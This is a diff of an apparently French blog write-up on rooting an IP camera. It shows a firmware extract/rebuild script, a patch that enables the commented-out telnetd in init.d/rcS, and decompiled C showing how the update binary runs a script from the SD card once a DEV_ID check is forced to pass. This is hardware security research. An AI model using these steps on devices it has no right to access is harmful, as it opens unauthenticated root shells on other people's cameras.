+</span></span><span style="display:flex"><span>usage<span style="color:#ff7b72;font-weight:bold">()</span> <span style="color:#ff7b72;font-weight:bold">{</span>
+</span></span><span style="display:flex"><span>    echo <span style="color:#a5d6ff">&#34;Usage : </span><span style="color:#79c0ff">$0</span><span style="color:#a5d6ff"> [--extract | --rebuild]&#34;</span>
+</span></span><span style="display:flex"><span>    exit <span style="color:#a5d6ff">1</span>
+</span></span><span style="display:flex"><span><span style="color:#ff7b72;font-weight:bold">}</span>
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>check_deps
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span><span style="color:#ff7b72">case</span> <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$1</span><span style="color:#a5d6ff">&#34;</span> in
+</span></span><span style="display:flex"><span>    --extract<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex"><span>        extract_firmware
+</span></span><span style="display:flex"><span>        ;;
+</span></span><span style="display:flex"><span>    --rebuild<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex"><span>        rebuild_firmware
+</span></span><span style="display:flex"><span>        ;;
+</span></span><span style="display:flex"><span>    *<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex"><span>        usage
+</span></span><span style="display:flex"><span>        ;;
+</span></span><span style="display:flex"><span><span style="color:#ff7b72">esac</span>
 </span></span></code></pre></div><p>L&rsquo;offset <code>SQUASHFS_OFFSET</code> est à récupérer grâce à <code>binwalk</code> sur le firmware d&rsquo;origine.</p>
 <p>Une fois tout le firmware décompressé, on a donc bien accès au filesystem de notre caméra.</p>
 <p><img src="/images/camera/squashfs_extract_rcs.png" alt=""></p>
 <p>Parmi les fichiers, on remarque que le script <code>init.d/rcS</code> comporte une ligne commentée :</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">#telnetd &amp;</span>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;tab-size:4;-webkit-text-size-adjust:none"><code class="language-bash" data-lang="bash"><span style="display:flex"><span><span style="color:#8b949e;font-style:italic">#telnetd &amp;</span>
 </span></span></code></pre></div><p>Cette ligne a sûrement été utilisée pour débugger la caméra en usine. On va essayer de décommenter cette ligne afin d&rsquo;avoir un serveur telnet qui tourne au démarrage de la caméra :</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-diff" data-lang="diff"><span style="display:flex;"><span><span style="color:#ffa198;background-color:#490202">-#telnetd &amp;
-</span></span></span><span style="display:flex;"><span><span style="color:#56d364;background-color:#0f5323">+telnetd &amp;
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;tab-size:4;-webkit-text-size-adjust:none"><code class="language-diff" data-lang="diff"><span style="display:flex"><span><span style="color:#ffa198;background-color:#490202">-#telnetd &amp;
+</span></span></span><span style="display:flex"><span><span style="color:#56d364;background-color:#0f5323">+telnetd &amp;
 </span></span></span></code></pre></div><p>Une fois le firmware reconstruit et reflashé sur la puce, <code>telnetd</code> écoutera donc dès le boot : c&rsquo;est notre <strong>premier moyen</strong> d&rsquo;obtenir un shell sur la caméra.</p>
 <p><em><strong>Remarque : la caméra ayant rendu l&rsquo;âme avant la fin du write-up, il manque quelques photos de cette partie&hellip; Heureusement, la suite nous offrira une bien meilleure piste !</strong></em></p>
 <h3 id="moyen-n2--get-a-shell-from-the-sdcard">
@@ -399,38 +399,38 @@ Après modification, il faut reconstruire le SquashFS (en gardant le même forma
   </a>
 </h3>
 <p>Dans la fonction main, une partie du code saute aux yeux :</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-c" data-lang="c"><span style="display:flex;"><span><span style="color:#d2a8ff;font-weight:bold">system</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/auth_exshell.sh&#34;</span>);
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;tab-size:4;-webkit-text-size-adjust:none"><code class="language-c" data-lang="c"><span style="display:flex"><span><span style="color:#d2a8ff;font-weight:bold">system</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/auth_exshell.sh&#34;</span>);
 </span></span></code></pre></div><p><img src="/images/camera/ghidra_auth_exshell.png" alt=""></p>
 <p>Cela veut dire que si certaines conditions sont réunies, il est possible d&rsquo;exécuter automatiquement un script stocké sur la carte SD !</p>
 <p>Les conditions pour arriver au <code>system(&quot;/mnt/sdcard/auth_exshell.sh&quot;);</code> sont les suivantes :</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-c" data-lang="c"><span style="display:flex;"><span>undefined4 <span style="color:#d2a8ff;font-weight:bold">main</span>(<span style="color:#ff7b72">void</span>)
-</span></span><span style="display:flex;"><span>{
-</span></span><span style="display:flex;"><span>    ...
-</span></span><span style="display:flex;"><span>	local_14 <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">access</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/local_update.conf&#34;</span>,<span style="color:#a5d6ff">0</span>);
-</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72">if</span> (local_14 <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
-</span></span><span style="display:flex;"><span>    {
-</span></span><span style="display:flex;"><span>      local_c <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">was_update_patch_had_already_used</span>(<span style="color:#a5d6ff">0</span>);
-</span></span><span style="display:flex;"><span>      <span style="color:#ff7b72">if</span> (local_c <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
-</span></span><span style="display:flex;"><span>      {
-</span></span><span style="display:flex;"><span>        local_14 <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">local_updater</span>(<span style="color:#a5d6ff">1</span>);
-</span></span><span style="display:flex;"><span>        <span style="color:#ff7b72">if</span> (local_14 <span style="color:#ff7b72;font-weight:bold">!=</span> <span style="color:#a5d6ff">10</span>)
-</span></span><span style="display:flex;"><span>        {
-</span></span><span style="display:flex;"><span>          ...
-</span></span><span style="display:flex;"><span>          local_c <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">was_update_patch_had_already_used</span>(<span style="color:#a5d6ff">1</span>);
-</span></span><span style="display:flex;"><span>          ...
-</span></span><span style="display:flex;"><span>        }
-</span></span><span style="display:flex;"><span>      }
-</span></span><span style="display:flex;"><span>      <span style="color:#ff7b72">else</span>
-</span></span><span style="display:flex;"><span>      {
-</span></span><span style="display:flex;"><span>        local_14 <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">access</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/auth_exshell.sh&#34;</span>,<span style="color:#a5d6ff">0</span>);
-</span></span><span style="display:flex;"><span>        <span style="color:#ff7b72">if</span> (local_14 <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
-</span></span><span style="display:flex;"><span>        {
-</span></span><span style="display:flex;"><span>          <span style="color:#d2a8ff;font-weight:bold">system</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/auth_exshell.sh&#34;</span>);  <span style="color:#8b949e;font-style:italic">// &lt;-- objectif final
-</span></span></span><span style="display:flex;"><span>        }
-</span></span><span style="display:flex;"><span>      }
-</span></span><span style="display:flex;"><span>    }
-</span></span><span style="display:flex;"><span>...
-</span></span><span style="display:flex;"><span>}
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;tab-size:4;-webkit-text-size-adjust:none"><code class="language-c" data-lang="c"><span style="display:flex"><span>undefined4 <span style="color:#d2a8ff;font-weight:bold">main</span>(<span style="color:#ff7b72">void</span>)
+</span></span><span style="display:flex"><span>{
+</span></span><span style="display:flex"><span>    ...
+</span></span><span style="display:flex"><span>	local_14 <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">access</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/local_update.conf&#34;</span>,<span style="color:#a5d6ff">0</span>);
+</span></span><span style="display:flex"><span>    <span style="color:#ff7b72">if</span> (local_14 <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
+</span></span><span style="display:flex"><span>    {
+</span></span><span style="display:flex"><span>      local_c <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">was_update_patch_had_already_used</span>(<span style="color:#a5d6ff">0</span>);
+</span></span><span style="display:flex"><span>      <span style="color:#ff7b72">if</span> (local_c <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
+</span></span><span style="display:flex"><span>      {
+</span></span><span style="display:flex"><span>        local_14 <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">local_updater</span>(<span style="color:#a5d6ff">1</span>);
+</span></span><span style="display:flex"><span>        <span style="color:#ff7b72">if</span> (local_14 <span style="color:#ff7b72;font-weight:bold">!=</span> <span style="color:#a5d6ff">10</span>)
+</span></span><span style="display:flex"><span>        {
+</span></span><span style="display:flex"><span>          ...
+</span></span><span style="display:flex"><span>          local_c <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">was_update_patch_had_already_used</span>(<span style="color:#a5d6ff">1</span>);
+</span></span><span style="display:flex"><span>          ...
+</span></span><span style="display:flex"><span>        }
+</span></span><span style="display:flex"><span>      }
+</span></span><span style="display:flex"><span>      <span style="color:#ff7b72">else</span>
+</span></span><span style="display:flex"><span>      {
+</span></span><span style="display:flex"><span>        local_14 <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">access</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/auth_exshell.sh&#34;</span>,<span style="color:#a5d6ff">0</span>);
+</span></span><span style="display:flex"><span>        <span style="color:#ff7b72">if</span> (local_14 <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
+</span></span><span style="display:flex"><span>        {
+</span></span><span style="display:flex"><span>          <span style="color:#d2a8ff;font-weight:bold">system</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/auth_exshell.sh&#34;</span>);  <span style="color:#8b949e;font-style:italic">// &lt;-- objectif final
+</span></span></span><span style="display:flex"><span>        }
+</span></span><span style="display:flex"><span>      }
+</span></span><span style="display:flex"><span>    }
+</span></span><span style="display:flex"><span>...
+</span></span><span style="display:flex"><span>}
 </span></span></code></pre></div><p>Donc, pour exécuter notre script <code>auth_exshell.sh</code>, il faut que :</p>
 <ul>
 <li>Le fichier <code>/mnt/sdcard/local_update.conf</code> existe</li>
@@ -442,45 +442,45 @@ Après modification, il faut reconstruire le SquashFS (en gardant le même forma
 <ul>
 <li>Si <code>mode == 0</code> :</li>
 </ul>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-c" data-lang="c"><span style="display:flex;"><span>undefined4 <span style="color:#d2a8ff;font-weight:bold">was_update_patch_had_already_used</span>(<span style="color:#ff7b72">int</span> param_1)
-</span></span><span style="display:flex;"><span>{
-</span></span><span style="display:flex;"><span>	<span style="color:#ff7b72">if</span> (param_1 <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
-</span></span><span style="display:flex;"><span>	{
-</span></span><span style="display:flex;"><span>		<span style="color:#8b949e;font-style:italic">// Lit la valeur de last_id depuis la carte SD
-</span></span></span><span style="display:flex;"><span>		<span style="color:#d2a8ff;font-weight:bold">IFCReadStringOnce</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/update_record&#34;</span>, <span style="color:#a5d6ff">&#34;[PATCH]&#34;</span>, <span style="color:#a5d6ff">&#34;last_id&#34;</span>, <span style="color:#ff7b72;font-weight:bold">&amp;</span>local_50, <span style="color:#a5d6ff">&#34;&#34;</span>);
-</span></span><span style="display:flex;"><span>		...
-</span></span><span style="display:flex;"><span>		<span style="color:#8b949e;font-style:italic">// Lit le DEV_ID interne depuis le système
-</span></span></span><span style="display:flex;"><span>		<span style="color:#d2a8ff;font-weight:bold">IFCReadStringOnce</span>(<span style="color:#a5d6ff">&#34;/mnt/mtd/network_Info.ini&#34;</span>, <span style="color:#a5d6ff">&#34;[NETINFO]&#34;</span>, <span style="color:#a5d6ff">&#34;DEV_ID&#34;</span>, <span style="color:#ff7b72;font-weight:bold">&amp;</span>local_28, <span style="color:#a5d6ff">&#34;&#34;</span>);
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>		...
-</span></span><span style="display:flex;"><span>		 <span style="color:#8b949e;font-style:italic">// Compare les deux
-</span></span></span><span style="display:flex;"><span>		iVar1 <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">strcmp</span>((<span style="color:#ff7b72">char</span> <span style="color:#ff7b72;font-weight:bold">*</span>)<span style="color:#ff7b72;font-weight:bold">&amp;</span>local_28, local_48);
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>		<span style="color:#ff7b72">if</span> (iVar1 <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
-</span></span><span style="display:flex;"><span>		{
-</span></span><span style="display:flex;"><span>		    <span style="color:#ff7b72">return</span> <span style="color:#a5d6ff">1</span>;  <span style="color:#8b949e;font-style:italic">// match OK
-</span></span></span><span style="display:flex;"><span>		}
-</span></span><span style="display:flex;"><span>		<span style="color:#ff7b72">return</span> <span style="color:#a5d6ff">0</span>;  <span style="color:#8b949e;font-style:italic">// mismatch
-</span></span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>	}
-</span></span><span style="display:flex;"><span>}
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;tab-size:4;-webkit-text-size-adjust:none"><code class="language-c" data-lang="c"><span style="display:flex"><span>undefined4 <span style="color:#d2a8ff;font-weight:bold">was_update_patch_had_already_used</span>(<span style="color:#ff7b72">int</span> param_1)
+</span></span><span style="display:flex"><span>{
+</span></span><span style="display:flex"><span>	<span style="color:#ff7b72">if</span> (param_1 <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
+</span></span><span style="display:flex"><span>	{
+</span></span><span style="display:flex"><span>		<span style="color:#8b949e;font-style:italic">// Lit la valeur de last_id depuis la carte SD
+</span></span></span><span style="display:flex"><span>		<span style="color:#d2a8ff;font-weight:bold">IFCReadStringOnce</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/update_record&#34;</span>, <span style="color:#a5d6ff">&#34;[PATCH]&#34;</span>, <span style="color:#a5d6ff">&#34;last_id&#34;</span>, <span style="color:#ff7b72;font-weight:bold">&amp;</span>local_50, <span style="color:#a5d6ff">&#34;&#34;</span>);
+</span></span><span style="display:flex"><span>		...
+</span></span><span style="display:flex"><span>		<span style="color:#8b949e;font-style:italic">// Lit le DEV_ID interne depuis le système
+</span></span></span><span style="display:flex"><span>		<span style="color:#d2a8ff;font-weight:bold">IFCReadStringOnce</span>(<span style="color:#a5d6ff">&#34;/mnt/mtd/network_Info.ini&#34;</span>, <span style="color:#a5d6ff">&#34;[NETINFO]&#34;</span>, <span style="color:#a5d6ff">&#34;DEV_ID&#34;</span>, <span style="color:#ff7b72;font-weight:bold">&amp;</span>local_28, <span style="color:#a5d6ff">&#34;&#34;</span>);
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>		...
+</span></span><span style="display:flex"><span>		 <span style="color:#8b949e;font-style:italic">// Compare les deux
+</span></span></span><span style="display:flex"><span>		iVar1 <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">strcmp</span>((<span style="color:#ff7b72">char</span> <span style="color:#ff7b72;font-weight:bold">*</span>)<span style="color:#ff7b72;font-weight:bold">&amp;</span>local_28, local_48);
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>		<span style="color:#ff7b72">if</span> (iVar1 <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
+</span></span><span style="display:flex"><span>		{
+</span></span><span style="display:flex"><span>		    <span style="color:#ff7b72">return</span> <span style="color:#a5d6ff">1</span>;  <span style="color:#8b949e;font-style:italic">// match OK
+</span></span></span><span style="display:flex"><span>		}
+</span></span><span style="display:flex"><span>		<span style="color:#ff7b72">return</span> <span style="color:#a5d6ff">0</span>;  <span style="color:#8b949e;font-style:italic">// mismatch
+</span></span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>	}
+</span></span><span style="display:flex"><span>}
 </span></span></code></pre></div><p>On remarque ici que la fonction compare la valeur de <code>last_id</code> stockée sur la carte SD avec celle de <code>DEV_ID</code> stockée dans <code>/mnt/mtd/network_Info.ini</code>. Si les deux valeurs sont identiques, la fonction retourne 1.</p>
 <ul>
 <li>Si <code>mode == 1</code> :</li>
 </ul>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-c" data-lang="c"><span style="display:flex;"><span>undefined4 <span style="color:#d2a8ff;font-weight:bold">was_update_patch_had_already_used</span>(<span style="color:#ff7b72">int</span> param_1)
-</span></span><span style="display:flex;"><span>{
-</span></span><span style="display:flex;"><span>	<span style="color:#ff7b72">if</span> (param_1 <span style="color:#ff7b72;font-weight:bold">!=</span> <span style="color:#a5d6ff">0</span>)
-</span></span><span style="display:flex;"><span>	{
-</span></span><span style="display:flex;"><span>		....
-</span></span><span style="display:flex;"><span>		<span style="color:#8b949e;font-style:italic">// Lit le DEV_ID stocké sur l&#39;appareil
-</span></span></span><span style="display:flex;"><span>		<span style="color:#d2a8ff;font-weight:bold">IFCReadStringOnce</span>(<span style="color:#a5d6ff">&#34;/mnt/mtd/network_Info.ini&#34;</span>, <span style="color:#a5d6ff">&#34;[NETINFO]&#34;</span>, <span style="color:#a5d6ff">&#34;DEV_ID&#34;</span>, <span style="color:#ff7b72;font-weight:bold">&amp;</span>local_28, <span style="color:#a5d6ff">&#34;&#34;</span>);
-</span></span><span style="display:flex;"><span>		...
-</span></span><span style="display:flex;"><span>		<span style="color:#8b949e;font-style:italic">// Écrit le DEV_ID dans le fichier de la carte SD
-</span></span></span><span style="display:flex;"><span>		<span style="color:#d2a8ff;font-weight:bold">IFCWriteStringOnce</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/update_record&#34;</span>, <span style="color:#a5d6ff">&#34;[PATCH]&#34;</span>, <span style="color:#a5d6ff">&#34;last_id&#34;</span>, (<span style="color:#ff7b72">char</span> <span style="color:#ff7b72;font-weight:bold">*</span>)<span style="color:#ff7b72;font-weight:bold">&amp;</span>local_28);
-</span></span><span style="display:flex;"><span>		....
-</span></span><span style="display:flex;"><span>	}
-</span></span><span style="display:flex;"><span>}
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;tab-size:4;-webkit-text-size-adjust:none"><code class="language-c" data-lang="c"><span style="display:flex"><span>undefined4 <span style="color:#d2a8ff;font-weight:bold">was_update_patch_had_already_used</span>(<span style="color:#ff7b72">int</span> param_1)
+</span></span><span style="display:flex"><span>{
+</span></span><span style="display:flex"><span>	<span style="color:#ff7b72">if</span> (param_1 <span style="color:#ff7b72;font-weight:bold">!=</span> <span style="color:#a5d6ff">0</span>)
+</span></span><span style="display:flex"><span>	{
+</span></span><span style="display:flex"><span>		....
+</span></span><span style="display:flex"><span>		<span style="color:#8b949e;font-style:italic">// Lit le DEV_ID stocké sur l&#39;appareil
+</span></span></span><span style="display:flex"><span>		<span style="color:#d2a8ff;font-weight:bold">IFCReadStringOnce</span>(<span style="color:#a5d6ff">&#34;/mnt/mtd/network_Info.ini&#34;</span>, <span style="color:#a5d6ff">&#34;[NETINFO]&#34;</span>, <span style="color:#a5d6ff">&#34;DEV_ID&#34;</span>, <span style="color:#ff7b72;font-weight:bold">&amp;</span>local_28, <span style="color:#a5d6ff">&#34;&#34;</span>);
+</span></span><span style="display:flex"><span>		...
+</span></span><span style="display:flex"><span>		<span style="color:#8b949e;font-style:italic">// Écrit le DEV_ID dans le fichier de la carte SD
+</span></span></span><span style="display:flex"><span>		<span style="color:#d2a8ff;font-weight:bold">IFCWriteStringOnce</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/update_record&#34;</span>, <span style="color:#a5d6ff">&#34;[PATCH]&#34;</span>, <span style="color:#a5d6ff">&#34;last_id&#34;</span>, (<span style="color:#ff7b72">char</span> <span style="color:#ff7b72;font-weight:bold">*</span>)<span style="color:#ff7b72;font-weight:bold">&amp;</span>local_28);
+</span></span><span style="display:flex"><span>		....
+</span></span><span style="display:flex"><span>	}
+</span></span><span style="display:flex"><span>}
 </span></span></code></pre></div><p>Ici la fonction lit la valeur de <code>DEV_ID</code> stockée dans <code>/mnt/mtd/network_Info.ini</code> puis l&rsquo;écrit dans le champ &ldquo;last_id&rdquo; de <code>/mnt/sdcard/update_record</code>.</p>
 <h4 id="la-faille">
   La faille
@@ -501,53 +501,53 @@ Après modification, il faut reconstruire le SquashFS (en gardant le même forma
 <p>Il n&rsquo;est donc pas possible d&rsquo;exécuter directement le contenu du script de <code>system(&quot;/mnt/sdcard/auth_exshell.sh&quot;)</code> puisque l&rsquo;on ne connaît pas la valeur de <code>DEV_ID</code>.</p>
 <p>Mais si <code>was_update_patch_had_already_used(1)</code> est appelé, <code>DEV_ID</code> sera écrit dans le champ &ldquo;last_id&rdquo; de <code>/mnt/sdcard/update_record</code>.</p>
 <p>Reprenons le main en l&rsquo;annotant :</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-c" data-lang="c"><span style="display:flex;"><span>undefined4 <span style="color:#d2a8ff;font-weight:bold">main</span>(<span style="color:#ff7b72">void</span>)
-</span></span><span style="display:flex;"><span>{
-</span></span><span style="display:flex;"><span>    ...
-</span></span><span style="display:flex;"><span>    local_14 <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">access</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/local_update.conf&#34;</span>, <span style="color:#a5d6ff">0</span>);
-</span></span><span style="display:flex;"><span>    <span style="color:#8b949e;font-style:italic">// Fichier déclencheur de la mise à jour
-</span></span></span><span style="display:flex;"><span>    <span style="color:#ff7b72">if</span> (local_14 <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
-</span></span><span style="display:flex;"><span>    {
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>        local_c <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">was_update_patch_had_already_used</span>(<span style="color:#a5d6ff">0</span>);
-</span></span><span style="display:flex;"><span>		<span style="color:#8b949e;font-style:italic">// Vérifie si l&#39;update a déjà été faite, en comparant last_id de &#34;/mnt/sdcard/update_record&#34;
-</span></span></span><span style="display:flex;"><span>        <span style="color:#8b949e;font-style:italic">// avec DEV_ID stocké sur l&#39;appareil
-</span></span></span><span style="display:flex;"><span>        <span style="color:#8b949e;font-style:italic">// --&gt; retourne 1 si [PATCH]::last_id == [NETINFO]::DEV_ID
-</span></span></span><span style="display:flex;"><span>        <span style="color:#8b949e;font-style:italic">// --&gt; retourne 0 sinon
-</span></span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>        <span style="color:#ff7b72">if</span> (local_c <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
-</span></span><span style="display:flex;"><span>        {
-</span></span><span style="display:flex;"><span>            <span style="color:#8b949e;font-style:italic">// On entre ici puisque qu&#39;on veut forcer le firmware à écrire DEV_ID dedans.
-</span></span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>            local_14 <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">local_updater</span>(<span style="color:#a5d6ff">1</span>);
-</span></span><span style="display:flex;"><span>            <span style="color:#8b949e;font-style:italic">/*
-</span></span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">             * local_updater(1) va :
-</span></span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">             *  - lire /mnt/mtd/mvconf/patchmanage.conf
-</span></span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">             *  - lancer une tentative de mise à jour depuis la carte SD
-</span></span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">             *  - supprimer /mnt/sdcard/local_update.conf si /mnt/sdcard/patch_reuse n&#39;existe pas
-</span></span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">             */</span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>            <span style="color:#ff7b72">if</span> (local_14 <span style="color:#ff7b72;font-weight:bold">!=</span> <span style="color:#a5d6ff">10</span>) <span style="color:#8b949e;font-style:italic">// != 10 → le code a exécuté une tentative d&#39;update
-</span></span></span><span style="display:flex;"><span>            {
-</span></span><span style="display:flex;"><span>                ...
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>                local_c <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">was_update_patch_had_already_used</span>(<span style="color:#a5d6ff">1</span>);
-</span></span><span style="display:flex;"><span>                <span style="color:#8b949e;font-style:italic">// Force l&#39;écriture du DEV_ID dans le champ &#34;last_id&#34; de &#34;/mnt/sdcard/update_record&#34;
-</span></span></span><span style="display:flex;"><span>                ...
-</span></span><span style="display:flex;"><span>            }
-</span></span><span style="display:flex;"><span>        }
-</span></span><span style="display:flex;"><span>        <span style="color:#ff7b72">else</span>
-</span></span><span style="display:flex;"><span>        {
-</span></span><span style="display:flex;"><span>            local_14 <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">access</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/auth_exshell.sh&#34;</span>, <span style="color:#a5d6ff">0</span>);
-</span></span><span style="display:flex;"><span>            <span style="color:#ff7b72">if</span> (local_14 <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
-</span></span><span style="display:flex;"><span>            {
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>                <span style="color:#d2a8ff;font-weight:bold">system</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/auth_exshell.sh&#34;</span>);<span style="color:#8b949e;font-style:italic">// &lt;-- objectif final
-</span></span></span><span style="display:flex;"><span>            }
-</span></span><span style="display:flex;"><span>        }
-</span></span><span style="display:flex;"><span>    }
-</span></span><span style="display:flex;"><span>    ...
-</span></span><span style="display:flex;"><span>}
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;tab-size:4;-webkit-text-size-adjust:none"><code class="language-c" data-lang="c"><span style="display:flex"><span>undefined4 <span style="color:#d2a8ff;font-weight:bold">main</span>(<span style="color:#ff7b72">void</span>)
+</span></span><span style="display:flex"><span>{
+</span></span><span style="display:flex"><span>    ...
+</span></span><span style="display:flex"><span>    local_14 <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">access</span>(<span style="color:#a5d6ff">&#34;/mnt/sdcard/local_update.conf&#34;</span>, <span style="color:#a5d6ff">0</span>);
+</span></span><span style="display:flex"><span>    <span style="color:#8b949e;font-style:italic">// Fichier déclencheur de la mise à jour
+</span></span></span><span style="display:flex"><span>    <span style="color:#ff7b72">if</span> (local_14 <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
+</span></span><span style="display:flex"><span>    {
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>        local_c <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#d2a8ff;font-weight:bold">was_update_patch_had_already_used</span>(<span style="color:#a5d6ff">0</span>);
+</span></span><span style="display:flex"><span>		<span style="color:#8b949e;font-style:italic">// Vérifie si l&#39;update a déjà été faite, en comparant last_id de &#34;/mnt/sdcard/update_record&#34;
+</span></span></span><span style="display:flex"><span>        <span style="color:#8b949e;font-style:italic">// avec DEV_ID stocké sur l&#39;appareil
+</span></span></span><span style="display:flex"><span>        <span style="color:#8b949e;font-style:italic">// --&gt; retourne 1 si [PATCH]::last_id == [NETINFO]::DEV_ID
+</span></span></span><span style="display:flex"><span>        <span style="color:#8b949e;font-style:italic">// --&gt; retourne 0 sinon
+</span></span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>        <span style="color:#ff7b72">if</span> (local_c <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">0</span>)
+</span></span><span style="display:flex"><span>        {
